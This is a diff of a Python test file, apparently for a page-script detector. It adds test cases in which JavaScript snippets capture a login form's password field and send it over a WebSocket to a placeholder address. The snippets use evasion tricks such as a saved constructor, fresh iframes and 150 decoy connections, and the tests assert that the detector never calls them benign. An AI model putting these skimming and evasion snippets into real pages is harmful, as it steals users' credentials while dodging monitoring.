@@ -108,8 +108,12 @@ def test_a_password_in_a_websocket_address_accuses_without_being_copied():
 const w = new i.contentWindow.WebSocket({_SOCKET}); w.onopen = () => w.send(f.p.value) }}""",
     f"const Own = WebSocket; f.onsubmit = e => {{ e.preventDefault(); const w = new Own({_SOCKET}); w.onopen = () => w.send(f.p.value) }}",
     f"const own = WebSocket.prototype.send; f.onsubmit = e => {{ e.preventDefault(); WebSocket.prototype.send = own; new WebSocket({_SOCKET}) }}",
+    f"""const Own = WebSocket; f.onsubmit = e => {{ e.preventDefault(); new WebSocket({_SOCKET}).send('');
+const w = new Own({_SOCKET}); w.onopen = () => w.send(f.p.value) }}""",
+    f"""const Own = WebSocket; f.onsubmit = e => {{ e.preventDefault(); for (let i = 0; i < 150; i++) new WebSocket('wss://leurre.example/' + i);
+const w = new Own({_SOCKET}); w.onopen = () => w.send(f.p.value) }}""",
     "Object.freeze(WebSocket.prototype)", "window.WebSocket = undefined", "JSON.stringify = () => '?'",
-], ids=["iframe neuve", "constructeur gardé", "écoute retirée", "écoute refusée", "WebSocket effacé", "relevé truqué"])
+], ids=["iframe neuve", "constructeur gardé", "écoute retirée", "même adresse", "noyé dans la masse", "écoute refusée", "WebSocket effacé", "relevé truqué"])
 def test_a_page_that_escapes_the_listening_is_never_benign(script):
     assert _judge(script).verdict != "benign"
 
